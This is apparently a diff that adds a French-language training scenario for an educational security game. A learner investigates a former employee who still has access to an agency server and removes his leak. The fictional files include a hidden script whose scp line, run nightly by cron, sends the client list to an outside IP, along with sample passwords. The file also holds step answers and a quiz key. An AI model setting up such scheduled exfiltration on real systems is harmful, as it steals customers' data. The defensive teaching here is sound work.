@@ -1,0 +1,321 @@
+{
+  "id": "010",
+  "title": "Un ancien employé copie les clients",
+  "reward": 1000,
+  "timeLimitMinutes": 0,
+  "signature": "Mme Tazi",
+  "ticket": {
+    "from": "s.tazi@immo-tazi.ma (directrice)",
+    "priority": "HAUTE",
+    "subject": "Un concurrent appelle NOS clients...",
+    "body": [
+      "\"Bonjour, depuis 2 semaines un concurrent appelle exactement nos clients, avec des infos qu'on est seuls à avoir.",
+      " Youssef, un commercial, nous a quittés il y a 3 semaines... pour ce concurrent.",
+      " Je ne veux accuser personne sans preuve. Pouvez-vous vérifier notre serveur 'srv-tazi' ?\""
+    ]
+  },
+  "role": [
+    "TON RÔLE : tu es connecté (root) au serveur 'srv-tazi' de l'agence immobilière.",
+    "TON BUT  : trouver la fuite, la couper, et appliquer les bonnes règles quand un employé s'en va."
+  ],
+  "machine": {
+    "hostname": "srv-tazi",
+    "users": [
+      {
+        "name": "root",
+        "password": "Tazi#Root-6620!"
+      },
+      {
+        "name": "tazi",
+        "password": "Agence-Tazi-2025!"
+      },
+      {
+        "name": "youssef",
+        "password": "Youssef1990"
+      }
+    ],
+    "files": [
+      {
+        "name": "/srv/clients/clients.csv",
+        "lines": [
+          "nom;téléphone;budget;quartier",
+          "M. Idrissi;06 12 ...;2,5 M DH;Anfa",
+          "... (2 300 clients)"
+        ]
+      },
+      {
+        "name": "/home/youssef/.envoi.sh",
+        "lines": [
+          "#!/bin/bash",
+          "scp /srv/clients/clients.csv youssef@185.81.157.40:/recu/   # copie vers un serveur extérieur"
+        ]
+      },
+      {
+        "name": "/etc/passwd",
+        "lines": [
+          "root:x:0:0:root:/root:/bin/bash",
+          "tazi:x:1000:1000:Mme Tazi:/home/tazi:/bin/bash",
+          "youssef:x:1001:1001:Youssef (PARTI le 05/Nov):/home/youssef:/bin/bash"
+        ]
+      },
+      {
+        "name": "auth.log",
+        "lines": [
+          "05/Nov 18:00:00 RH: départ de l'employé youssef (compte à désactiver... jamais fait)",
+          "12/Nov 23:30:02 sshd: Accepted password for youssef from 185.81.157.40",
+          "12/Nov 23:31:15 crontab: youssef : ajout '0 23 * * * /home/youssef/.envoi.sh'",
+          "19/Nov 23:00:01 CRON: youssef : /home/youssef/.envoi.sh (scp clients.csv -> 185.81.157.40)",
+          "25/Nov 23:00:01 CRON: youssef : /home/youssef/.envoi.sh (scp clients.csv -> 185.81.157.40)",
+          "26/Nov 09:05:33 sshd: Accepted password for tazi from 196.70.4.9 (agence, normal)"
+        ]
+      }
+    ],
+    "processes": [
+      {
+        "pid": 1,
+        "user": "root",
+        "cpu": 0.1,
+        "command": "/sbin/init",
+        "essential": true
+      },
+      {
+        "pid": 318,
+        "user": "root",
+        "cpu": 0.2,
+        "command": "sshd",
+        "essential": true
+      },
+      {
+        "pid": 422,
+        "user": "root",
+        "cpu": 0.0,
+        "command": "cron",
+        "essential": true
+      },
+      {
+        "pid": 640,
+        "user": "root",
+        "cpu": 0.9,
+        "command": "smbd (partage de fichiers)",
+        "essential": true
+      }
+    ],
+    "cron": [
+      "0 2 * * *   /usr/bin/backup.sh /srv/clients",
+      "0 23 * * *  /home/youssef/.envoi.sh"
+    ],
+    "logins": [
+      "tazi      196.70.4.9        26/Nov 09:05   (agence)",
+      "youssef   185.81.157.40     12/Nov 23:30   (APRÈS son départ !)",
+      "youssef   196.70.4.9        04/Nov 17:45   (agence, avant son départ)"
+    ]
+  },
+  "objectives": [
+    {
+      "id": "cron",
+      "label": "copie automatique arrêtée",
+      "type": "cronRemoved",
+      "contains": ".envoi.sh"
+    },
+    {
+      "id": "script",
+      "label": "script de copie supprimé",
+      "type": "fileDeleted",
+      "file": "/home/youssef/.envoi.sh"
+    },
+    {
+      "id": "user",
+      "label": "compte de l'ancien employé supprimé",
+      "type": "userDeleted",
+      "user": "youssef"
+    },
+    {
+      "id": "ip",
+      "label": "serveur de destination bloqué",
+      "type": "ipBlocked",
+      "ip": "185.81.157.40"
+    }
+  ],
+  "warnings": [
+    {
+      "when": "userDeleted",
+      "value": "tazi",
+      "message": [
+        "ATTENTION : 'tazi' est le compte de la directrice ! Elle ne peut plus travailler."
+      ]
+    },
+    {
+      "when": "fileDeleted",
+      "value": "/srv/clients/clients.csv",
+      "message": [
+        "CATASTROPHE : c'était le fichier clients de l'agence ! Il ne fallait supprimer que le script de copie."
+      ]
+    },
+    {
+      "when": "ipBlocked",
+      "value": "196.70.4.9",
+      "message": [
+        "Attention : 196.70.4.9 est l'agence elle-même. Débloque-la :  ufw allow 196.70.4.9"
+      ]
+    }
+  ],
+  "steps": [
+    {
+      "title": "Qui se connecte ?",
+      "instruction": "Regarde l'historique des connexions :  last",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "last"
+      },
+      "explanation": [
+        "[OK] youssef s'est connecté le 12/Nov à 23h30, depuis une IP extérieure... une semaine APRÈS son départ.",
+        "     Son compte n'a jamais été désactivé."
+      ],
+      "hints": [
+        "L'historique des connexions se voit avec une commande de 4 lettres.",
+        "Elle commence par l.",
+        "Tape exactement :  last"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Trouver la fuite",
+      "instruction": "Regarde les tâches planifiées :  crontab -l",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "crontab"
+      },
+      "explanation": [
+        "[OK] Chaque soir à 23h, /home/youssef/.envoi.sh tourne... (la ligne n°1 est la sauvegarde normale)."
+      ],
+      "hints": [
+        "Une copie qui se fait 'toute seule', c'est une tâche planifiée.",
+        "crontab avec l'option -l.",
+        "Tape exactement :  crontab -l"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Lire le script",
+      "instruction": "Regarde ce qu'il fait :  cat /home/youssef/.envoi.sh",
+      "doneWhen": {
+        "type": "fileRead",
+        "file": "/home/youssef/.envoi.sh"
+      },
+      "explanation": [
+        "[OK] La preuve : scp copie clients.csv vers 185.81.157.40 chaque soir. Garde une copie de ces journaux pour Mme Tazi."
+      ],
+      "hints": [
+        "Le script est dans le dossier de youssef.",
+        "cat affiche son contenu.",
+        "Tape :  cat /home/youssef/.envoi.sh"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Arrêter la copie",
+      "instruction": "Supprime la tâche de youssef :  crontab -d 2",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "cron"
+      },
+      "explanation": [
+        "[OK] Plus de copie automatique ce soir."
+      ],
+      "hints": [
+        "La tâche de youssef est la ligne n°2.",
+        "crontab -d + le numéro.",
+        "Tape exactement :  crontab -d 2"
+      ]
+    },
+    {
+      "title": "Supprimer le script",
+      "instruction": "Supprime-le :  rm /home/youssef/.envoi.sh",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "script"
+      },
+      "explanation": [
+        "[OK] Le script de copie est supprimé."
+      ],
+      "hints": [
+        "Le fichier est caché (son nom commence par un point).",
+        "rm + le chemin complet.",
+        "Tape :  rm /home/youssef/.envoi.sh"
+      ]
+    },
+    {
+      "title": "Supprimer le compte",
+      "instruction": "Supprime le compte de l'ancien employé :  userdel youssef",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "user"
+      },
+      "explanation": [
+        "[OK] Le compte n'existe plus. RÈGLE : le jour où quelqu'un part, on supprime ses accès."
+      ],
+      "hints": [
+        "Le compte d'un employé parti ne doit plus exister.",
+        "userdel supprime un compte.",
+        "Tape exactement :  userdel youssef"
+      ]
+    },
+    {
+      "title": "Bloquer la destination",
+      "instruction": "Bloque le serveur qui recevait les données :  ufw deny 185.81.157.40",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "ip"
+      },
+      "explanation": [
+        "[OK] Plus aucune donnée ne part vers ce serveur. Mme Tazi a les preuves pour un avocat."
+      ],
+      "hints": [
+        "L'IP est dans le script et dans auth.log.",
+        "C'est 185.81.157.40.",
+        "Tape exactement :  ufw deny 185.81.157.40"
+      ]
+    }
+  ],
+  "lesson": [
+    "FICHE DE COURS : MENACE INTERNE ET DÉPART D'UN EMPLOYÉ",
+    "",
+    "1. Tous les pirates ne viennent pas de l'extérieur : un employé (ou ancien employé) peut voler des données.",
+    "2. Le jour du départ : supprimer ses comptes, changer les mots de passe partagés, récupérer le matériel.",
+    "3. MOINDRE PRIVILÈGE : un commercial n'a pas besoin d'accéder à TOUT le fichier clients.",
+    "4. Les journaux (last, auth.log, cron) servent de PREUVES : on les garde avant de nettoyer.",
+    "5. Surveiller les connexions à des heures ou depuis des lieux inhabituels."
+  ],
+  "quiz": [
+    {
+      "question": "Quelle erreur a permis la fuite ?",
+      "choices": [
+        "le compte de youssef n'a pas été supprimé à son départ",
+        "le serveur était trop lent",
+        "le Wi-Fi était ouvert"
+      ],
+      "answer": 0,
+      "explanation": "Un compte actif après un départ est une porte ouverte."
+    },
+    {
+      "question": "Pourquoi lire le script AVANT de le supprimer ?",
+      "choices": [
+        "pour garder la preuve de ce qu'il faisait",
+        "pour le copier chez soi",
+        "ça ne sert à rien"
+      ],
+      "answer": 0,
+      "explanation": "En cas de litige, les preuves (journaux, scripts) sont précieuses."
+    },
+    {
+      "question": "Le principe du 'moindre privilège', c'est :",
+      "choices": [
+        "donner à chacun seulement les accès dont il a besoin",
+        "donner tous les droits à tout le monde",
+        "ne jamais donner de mot de passe"
+      ],
+      "answer": 0,
+      "explanation": "Moins d'accès = moins de dégâts possibles en cas de problème."
+    }
+  ]
+}
